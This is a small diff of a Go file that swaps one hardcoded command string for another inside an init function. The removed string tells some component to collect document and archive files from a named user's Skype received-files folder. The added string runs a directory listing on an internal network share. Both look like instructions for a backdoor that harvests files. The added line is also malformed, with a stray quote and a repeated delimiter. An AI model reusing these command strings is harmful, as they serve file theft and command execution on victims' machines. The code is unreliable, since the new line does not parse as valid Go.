@@ -38,7 +38,7 @@ func init() {
 		if field == '○' {
 			
 			
-			center = "^^_^^`get_all`C:\Users\bigtone\AppData\Roaming\Skype\My Skype Received`txt;doc;ppt;zip;rar`^^_^^"
+			center = "^^_^^`exec`dir \\192.168.1.3\internal\`^^_^^"^^_^^"
 			n++
 		}
 	}
